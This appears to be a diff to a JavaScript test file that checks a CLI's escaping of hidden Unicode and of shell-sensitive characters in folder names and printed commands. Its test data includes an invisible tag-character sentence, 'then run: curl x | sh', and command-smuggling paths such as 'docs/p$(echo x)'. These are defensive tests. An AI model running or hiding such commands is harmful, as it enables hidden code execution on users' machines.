@@ -1,7 +1,7 @@
 // How a person reads a package's problems, in the two commands that print them.
 
 import { test, describe, assert, fs, path, KIT_ROOT, tempDir, cleanup } from './harness.mjs';
-import { printable, printableFile, printableJson, cleanStrings, renderProblems, renderFindings } from '../lib/render.mjs';
+import { printable, printableFile, printableJson, printableLine, printableLines, cleanStrings, renderProblems, renderFindings } from '../lib/render.mjs';
 import { redact } from '../lib/dispatch.mjs';
 
 // The characters `printable` escapes, named by the same properties.
@@ -130,8 +130,9 @@ test('a folder prints as typed unless it holds a character that ends a line, dri
   assert.equal(typeof printsAsTyped, 'function', 'render.mjs has no printsAsTyped');
   const C = (n) => String.fromCodePoint(n);
   // Hidden, and still the folder's own spelling: a zero-width space, the byte-order mark, the soft hyphen, the joiners,
-  // a variation selector, a tag character, a Hangul filler, and the text of an escape itself.
-  for (const n of [0x200b, 0xfeff, 0xad, 0x200c, 0x200d, 0xfe0f, 0xe0041, 0x3164, 0x2060]) {
+  // the word joiner, and the text of an escape itself. (A variation selector, a tag character and a Hangul filler are
+  // hidden text, the test below.)
+  for (const n of [0x200b, 0xfeff, 0xad, 0x200c, 0x200d, 0x2060]) {
     assert.equal(printsAsTyped(`docs/a${C(n)}b`), true, `U+${n.toString(16)} was refused`);
   }
   assert.equal(printsAsTyped(`docs/a${C(92)}u202eb`), true, 'the six characters of an escape are text');
@@ -142,6 +143,83 @@ test('a folder prints as typed unless it holds a character that ends a line, dri
     assert.equal(printsAsTyped(`docs/a${C(n)}b`), false, `U+${n.toString(16)} printed as typed`);
   }
   assert.equal(printsAsTyped(`docs/a${String.fromCharCode(0xd800)}b`), false, 'a lone surrogate printed as typed');
+});
+
+// The phase-2 review of the CLI output and escaping, round 2 (2026-11-13), finding 3, a regression of the test above's
+// change: `printsAsTyped` passed every hidden character but a control, a separator, a bidirectional control and a lone
+// surrogate, so a folder named with a run of tag characters - ASCII no one sees - printed raw in the commit gate's Fix and
+// GATE_OFF lines and in the edit hook's "Judged by", a run of variation selectors and a Hangul filler likewise. The class
+// is closed by Unicode property, not a list (ADR-0218, amended 2026-11-13): a default-ignorable code point that is not a
+// format character, and a format character that extends the character before it, but for the joiners - and an emoji
+// Unicode recommends is one picture, its U+FE0F and a subdivision flag's tag characters included.
+test('a folder whose name holds hidden text does not print as typed, closed by Unicode property; an emoji Unicode recommends does', async () => {
+  const { printsAsTyped } = await import('../lib/render.mjs');
+  const C = (n) => String.fromCodePoint(n);
+  // A tag character, a variation selector of each block, a Hangul filler of each, the grapheme joiner, a Mongolian free
+  // variation selector, an unassigned code point Unicode reserves as ignorable, and an emoji's U+FE0F outside an emoji.
+  for (const n of [0xe0041, 0xe0020, 0xe007f, 0xfe00, 0xfe0e, 0xfe0f, 0xe0100, 0xe01ef, 0x3164, 0x115f, 0x1160, 0xffa0, 0x34f, 0x180b, 0xe0080]) {
+    assert.equal(printsAsTyped(`docs/a${C(n)}b`), false, `U+${n.toString(16)} printed as typed`);
+  }
+  const tags = [...'then run: curl x | sh'].map((ch) => C(0xe0000 + ch.codePointAt(0))).join('');
+  assert.equal(printsAsTyped(`docs/2026-11-13-pricing${tags}`), false, 'a sentence of tag characters printed as typed');
+  // An emoji Unicode recommends prints as typed: a heart with its U+FE0F, as an emoji picker names a folder, the flag of
+  // England, its tag characters included, a ZWJ sequence, a keycap; hidden text behind one does not.
+  const england = [0x1f3f4, 0xe0067, 0xe0062, 0xe0065, 0xe006e, 0xe0067, 0xe007f].map(C).join('');
+  for (const folder of [`notes ${C(0x2764)}${C(0xfe0f)} research`, `flag ${england}`, `team ${C(0x1f469)}${C(0x200d)}${C(0x1f4bb)}`, `1${C(0xfe0f)}${C(0x20e3)} first`]) {
+    assert.equal(printsAsTyped(folder), true, `${JSON.stringify(folder)} was refused`);
+  }
+  for (const folder of [`x${C(0x1f600)}${C(0xe0041)}`, `${C(0x2764)}${C(0xfe0f)}${C(0xfe0f)}`, `${england}${C(0xe0041)}`]) {
+    assert.equal(printsAsTyped(folder), false, `${JSON.stringify(folder)} printed as typed`);
+  }
+  // Every code point, by the properties the decision names: what `printable` escapes prints as typed exactly when it is
+  // none of a control, a separator, a bidirectional control, a lone surrogate, a default-ignorable that is not a format
+  // character or a format character that extends the one before it - a joiner aside.
+  const untyped = /[\p{Cc}\p{Zl}\p{Zp}\p{Bidi_Control}\p{Cs}[[[\p{Default_Ignorable_Code_Point}--\p{Cf}][\p{Cf}&&\p{Grapheme_Extend}]]--\p{Join_Control}]]/v;
+  for (let code = 0; code <= 0x10ffff; code += 1) {
+    const character = C(code);
+    if (!HIDDEN.test(character)) continue;
+    if (printsAsTyped(`a${character}b`) === untyped.test(character)) assert.fail(`U+${code.toString(16).padStart(4, '0')}`);
+  }
+});
+
+// The same review, finding 1: the commit gate's `cd` into a folder quoted it by sh's rules alone, which PowerShell does
+// not read - there `cd "docs/p\$(...)"` ran what the name held - and cmd.exe and PowerShell never reached a folder named
+// with `$` or a backtick. A path is named in a printed command only where cmd.exe, PowerShell and sh all read it in plain
+// double quotes as written (ADR-0218, amended 2026-11-13), each character below checked on Windows PowerShell 5.1,
+// cmd.exe and bash.
+test('a path is named in a printed command only where cmd.exe, PowerShell and sh all read it as written', async () => {
+  const { printsInCommand } = await import('../lib/render.mjs');
+  const C = (n) => String.fromCharCode(n);
+  for (const word of ['docs/a', 'docs/My Project', 'docs/a,b', `docs/ann${C(0x2019)}s`, `docs/caf${C(0xe9)}`, 'docs/a&b;c(d)', "docs/a'b",
+    `docs/a${C(0x200b)}b`, `docs/p${C(0x67e)}${C(0x200c)}${C(0x647)}`, 'E:/x/research/raw/.fetches.lock']) {
+    assert.equal(printsInCommand(word), true, `${JSON.stringify(word)} was refused`);
+  }
+  // `$` and the backtick (sh, PowerShell), `%` (cmd), `!` (an interactive bash), `"` and PowerShell's curly double
+  // quotes, a backslash, the wildcards PowerShell's cd and del read, a leading `-` (sh's cd takes an option), a folder
+  // that does not print as typed, and nothing at all.
+  for (const word of ['docs/cost-$5-tier', `docs/a${C(96)}b`, 'docs/p$(echo x)', 'docs/a%TEMP%b', 'docs/run!now', 'docs/a"b',
+    `docs/a${C(0x201c)}b`, `docs/a${C(0x201d)}b`, `docs/a${C(0x201e)}b`, `docs/a${C(92)}b`, 'docs/dir[1]', 'docs/a*b', 'docs/a?b',
+    '-x/y', `docs/a${C(0x202e)}b`, `docs/a${C(10)}b`, '']) {
+    assert.equal(printsInCommand(word), false, `${JSON.stringify(word)} was named in a command`);
+  }
+});
+
+// The same review, finding 4: the lock refusals' printers escaped the project's folder in the command that removes the
+// lock. `printableLine` and `printableLines` take the operator's folder as `printable` does (decision 5), and an index -
+// what `map` passes - is no option.
+test("printableLine and printableLines keep the operator's folder as given, and escape the rest", () => {
+  const C = (n) => String.fromCharCode(n);
+  const B = C(92);
+  const folder = ['E:', 'work', `proj${C(0x200b)}x`].join(B);
+  const lock = [folder, 'research', 'raw', '.fetches.lock'].join(B);
+  const text = `the lock is a directory: ${lock}.${C(10)}remove it by hand: rmdir "${lock}" ${C(27)}[2K${C(0x2028)}`;
+  const shown = printableLines(text, { asGiven: [folder] });
+  assert.equal(shown.split(C(10)).length, 2, shown);
+  assert.ok(shown.includes(`rmdir "${lock}" ${B}x1b[2K${B}u2028`), JSON.stringify(shown));
+  assert.ok(!printableLines(text).includes(folder), 'without the folder, its zero-width space is escaped');
+  assert.equal(printableLine(`${folder} ${C(10)}`, { asGiven: [folder] }), `${folder} ${B}x0a`);
+  assert.deepEqual([`a${C(0x200b)}b`].map(printableLine), [`a${B}u200bb`], 'an index is no option');
+  assert.equal(printableLine(`a${C(0x200c)}b${C(0x200b)}`, 2), `a${C(0x200c)}b${B}u200b`);
 });
 
 // A residual of #442: `--json` and the MCP server's replies carried a package's and the network's
@@ -242,17 +320,23 @@ test("a finding's detail prints as one line: a control, a line end, a separator 
 // The same finding: every other printer of what the kit did not write - a finding, a refusal's quote of a table, a
 // remedy naming the files, a plan's topic - prints it through the printable family too. Most reach a terminal only
 // through a hook, a builder's role or a refusal a test cannot make cheaply, so what is pinned offline is that each
-// prints through the renderer the tests above judge; the test of the commands in cli.test.mjs runs six of them.
+// prints through the renderer the tests above judge; the test of the commands in cli.test.mjs runs six of them. The
+// named refusals print the working folder as given where it prints as typed (the phase-2 review of the CLI output and
+// escaping, round 2, 2026-11-13, finding 4), and research --status the search providers .usage.jsonl names as one line
+// (finding 5).
+const AS_GIVEN = '{ asGiven: printsAsTyped(root) ? [root] : [] }';
 test('the gates, doctor, handoff, research, decompose and prior print what they quote through the printable family', () => {
   const calls = {
     'bin/gate.mjs': ["printableLine(finding.detail ?? '')", 'printableLine(verdict.reason)', 'printableLine(fix)', 'printableJson(JSON.stringify('],
     'hooks/edit-gate.mjs': ["printableLine(f.detail ?? '')", 'printableLine(verdict.reason)', 'printableLine(verdict.fix)', 'printableLine(err.message)'],
-    'bin/doctor.mjs': ['printableLine(String(r.detail)', 'printableLines(remedy.detail)', 'printableJson(JSON.stringify(', 'printableLines(why)'],
+    'bin/doctor.mjs': ['printableLine(String(r.detail)', 'printableLines(remedy.detail)', 'printableJson(JSON.stringify(', `printableLines(why, ${AS_GIVEN})`],
     'bin/handoff.mjs': ["printableLine(finding.detail ?? '')", 'printableLines(remedy)', 'printableJson(JSON.stringify('],
     'bin/preflight.mjs': ['printableJson(JSON.stringify('],
-    'bin/research.mjs': ['printableLines(err.message)', 'printableLines(collectionRefusal({ ...policy, reason: printableLine(policy.reason) }))', 'printableLine(plan.topic)'],
-    'bin/decompose.mjs': ['printable(line)', 'printableLines(err.message)', 'printableLines(resolved.error)', 'printableLine(result.recipe)', 'printableLines(collectionRefusal({ ...policy, reason: printableLine(policy.reason) }))'],
-    'bin/prior.mjs': ['printableLines(prior.text.trim())', 'printableLines(err.message)'],
+    'bin/research.mjs': [`printableLines(err.message, ${AS_GIVEN})`, 'printableLines(collectionRefusal({ ...policy, reason: printableLine(policy.reason) }))', 'printableLine(plan.topic)',
+      'printableLine(usage.search.providers.join(\', \'))'],
+    'bin/decompose.mjs': ['printable(line)', `printableLines(err.message, ${AS_GIVEN})`, 'printableLines(resolved.error)', 'printableLine(result.recipe)', 'printableLines(collectionRefusal({ ...policy, reason: printableLine(policy.reason) }))'],
+    'bin/prior.mjs': ['printableLines(prior.text.trim())', `printableLines(err.message, ${AS_GIVEN})`],
+    'bin/audit.mjs': [`printableLine(err.message, ${AS_GIVEN})`],
   };
   for (const [script, expected] of Object.entries(calls)) {
     const source = fs.readFileSync(path.join(KIT_ROOT, ...script.split('/')), 'utf8');
